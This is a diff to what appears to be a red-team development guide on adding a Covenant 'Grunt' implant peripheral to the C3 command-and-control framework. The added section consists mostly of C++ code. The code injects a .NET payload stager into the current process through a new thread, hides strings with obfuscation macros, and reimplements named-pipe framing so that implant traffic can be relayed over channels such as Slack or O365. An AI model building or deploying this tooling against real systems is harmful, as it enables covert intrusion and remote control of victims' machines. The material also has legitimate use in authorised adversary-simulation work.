@@ -278,7 +278,7 @@ The second step involves parsing the user supplied data and then fudging a reque
 
 ```
 
-The final 2 lines of the Covenant connector's constructor may cause confusion. The listener that is created does not expect direct connections from Grunts. Instead, the C2Bridge project is meant to be used as a middle man. This is demonstrated in the Video here [[Video]].
+The final 2 lines of the Covenant connector's constructor may cause confusion. The listener that is created does not expect direct connections from Grunts. Instead, the C2Bridge project is meant to be used as a middle man. This is demonstrated in the Video here "Video".
 
 ## Payload Generation
 
@@ -382,3 +382,203 @@ if (binderId.empty() || pipename.empty())
 }
 
 ```
+
+## Adding the Grunt Peripheral
+
+As described, when testing the code above we cheated by adding a call the `GeneratePayload` in the connector's constructor. What we actually need to do is add a Peripheral called `Grunt` to C3. In similar fashion to how the Covenant.cpp connector code was developed, we start by copying `/Src/Common/MWR/C3/Interfaces/Peripherals/Beacon.cpp` to `Src/Common/MWR/C3/Interfaces/Peripherals/Grunt.cpp` - the same is done for the header files. 
+
+
+**Stage 1 - Getting User Input**
+
+In order to get user input that is passed to the Covenant connector `GeneratePayload` method, we need to edit the Grunt Peripheral's `GetCapability` function:
+
+```c++
+MWR::ByteView MWR::C3::Interfaces::Peripherals::Grunt::GetCapability()
+{
+	return R"(
+{
+	"create":
+	{
+		"arguments":
+		[
+			{
+				"type": "string",
+				"name": "Pipe name",
+				"min": 4,
+				"randomize": true,
+				"description": "Name of the pipe Beacon uses for communication."
+			},
+			{
+				"type": "int32",
+				"min": 1,
+				"defaultValue" : 30,
+				"name": "Delay",
+				"description": "Delay"
+			},
+			{
+				"type": "int32",
+				"min": 0,
+				"defaultValue" : 30,
+				"name": "Jitter",
+				"description": "Jitter"
+			},
+			{
+				"type": "int32",
+				"min": 10,
+				"defaultValue" : 30,
+				"name": "Connect Attempts",
+				"description": "Number of attempts to connect to SMB Pipe"
+			}
+		]
+	},
+	"commands": []
+}
+)";
+}
+```
+
+**Stage 2 - Grunt Execution**
+
+As Covenant is a .NET framework, this process is far more involved than what occurs with CobaltStrike's beacons. For brevity only key points will be described.
+
+First and foremost, when the user submits the form above and a payload is generated, this is eventually passed to the Relay through whatever channel it is communicating over, which in-turn calls the appropriate peripheral's constructor. The flow shown below may describe this best:
+
+1. User submits AddPeripheralGrunt form from a Relay command centre
+
+2. C3 Gateway calls Covenant's `GeneratePayload` method
+
+3. C3 Gateway sends generated payload to the relay over Slack/O365 or whatever channel has been setup
+
+4. Relay calls the constructor defined in Grunt.cpp.
+
+The constructor for a Grunt is slightly complex, essentially we execute the .NET assembly in our own CLR instance running in a seperate thread. Note the `arguments.Read` call below, these are passed in the same order they are presented in the web form.
+
+```c++
+MWR::C3::Interfaces::Peripherals::Grunt::Grunt(ByteView arguments)
+{
+
+	auto [pipeName, payload, connectAttempts] = arguments.Read<std::string, ByteVector, uint32_t>();
+	
+	BYTE *x = (BYTE *)payload.data();
+	SIZE_T len = payload.size();
+
+	//Setup the arguments to run the .NET assembly in a seperate thread.
+	namespace SEH = MWR::WinTools::StructuredExceptionHandling;
+	SEH::gruntArgs args;
+	args.gruntStager = x;
+	args.len = len;
+	args.func = RuntimeV4Host;
+
+
+	// Inject the payload stage into the current process.
+	if (!CreateThread(NULL, 0, reinterpret_cast<LPTHREAD_START_ROUTINE>(SEH::SehWrapperCov), &args, 0, nullptr))
+		throw std::runtime_error{ OBF("Couldn't run payload: ") + std::to_string(GetLastError()) + OBF(".") };
+
+	std::this_thread::sleep_for(std::chrono::milliseconds{ 30 }); // Give Grunt thread time to start pipe.
+	for (int i = 0; i < connectAttempts; i++)
+	{
+		try
+		{
+			m_Pipe = WinTools::AlternatingPipe{ ByteView{ pipeName } };
+			return;
+		}
+		catch (std::exception& e)
+		{
+			// Sleep between trials.
+			Log({ OBF_SEC("Grunt constructor: ") + e.what(), LogMessage::Severity::DebugInformation });
+			std::this_thread::sleep_for(std::chrono::milliseconds{ 100 });
+		}
+	}
+	
+	throw std::runtime_error{ OBF("Grunt creation failed") };
+}
+
+```
+
+**Stage 3 - Updating Read/Write Methods**
+
+The final stage of this integration involves making a change as to how the C3 Relay communicates with the SMB Grunt. Simply put, C3 needs to match how the C2 framework it is communicating with reads and writes data. For example, the SMB Grunt writes data as such:
+
+```c#
+public static void Write(PipeStream pipe, byte[] bytes)
+        {
+            byte[] compressed = Compress(bytes);
+            byte[] size = new byte[4];
+            size[0] = (byte)(compressed.Length >> 24);
+            size[1] = (byte)(compressed.Length >> 16);
+            size[2] = (byte)(compressed.Length >> 8);
+            size[3] = (byte)compressed.Length;
+            pipe.Write(size, 0, size.Length);
+            var writtenBytes = 0;
+            while (writtenBytes < compressed.Length)
+            {
+                int bytesToWrite = Math.Min(compressed.Length - writtenBytes, 1024);
+                pipe.Write(compressed, writtenBytes, bytesToWrite);
+                writtenBytes += bytesToWrite;
+            }
+        }
+```
+
+In order for the C3 Relay to read this data, we must alter the named pipe communications. This requires creating a custom named pipe communication specific to Covenant. Essentially, we create a new read method `ReadCov` in `/Src/Common/MWR/WinTools/Pipe.cpp` as part of the `AlternatingPipe` class. This method reflects how an SMB Grunt writes data.
+
+```c++
+MWR::ByteVector MWR::WinTools::AlternatingPipe::ReadCov()
+{
+	DWORD temp = 0, total = 0;
+	if (WaitForSingleObject(m_Event.get(), 0) != WAIT_OBJECT_0)
+		return{};
+
+	//The SMB Grunt writes the size of the chunk in a loop like the below, mimic that here.
+	BYTE size[4] = { 0 };
+	int totalReadBytes = 0;
+	for(int i = 0; i < 4; i++)
+		ReadFile(m_Pipe.get(), size + i, 1, &temp, NULL);
+	
+
+	DWORD32 len = (size[0] << 24) + (size[1] << 16) + (size[2] << 8) + size[3];
+
+	ByteVector buffer;
+	buffer.resize(len);
+
+	//Now read the actual data
+	DWORD read = 0;
+	temp = 0;
+	while (total < len) {
+		bool didRead = ReadFile(m_Pipe.get(), (LPVOID)& buffer[read], len - total, &temp,
+			NULL);
+		total += temp;
+		read += temp;
+	}
+
+	return buffer;
+
+}
+
+```
+
+Back in the Grunt.cpp code, we alter the `OnReceiveFromPeripheral` method to make use of this new logic:
+
+```c++
+MWR::ByteVector MWR::C3::Interfaces::Peripherals::Grunt::OnReceiveFromPeripheral()
+{	
+	std::unique_lock<std::mutex> lock{ m_Mutex };
+	m_ConditionalVariable.wait(lock, [this]() { return m_ReadingState || m_Close; });
+	
+	if(m_Close)
+		return {};
+
+	// Read
+	auto ret = m_Pipe->ReadCov();
+	
+	m_ReadingState = false;
+	lock.unlock();
+	m_ConditionalVariable.notify_one();
+	
+	return  ret;
+	
+}
+
+```
+
+Similarly, the Grunt Peripheral's `OnCommandFromConnector` method is altered to call `m_Pipe->WriteCov();`, which in-turn reflects how an SMB Grunt reads data. 
+
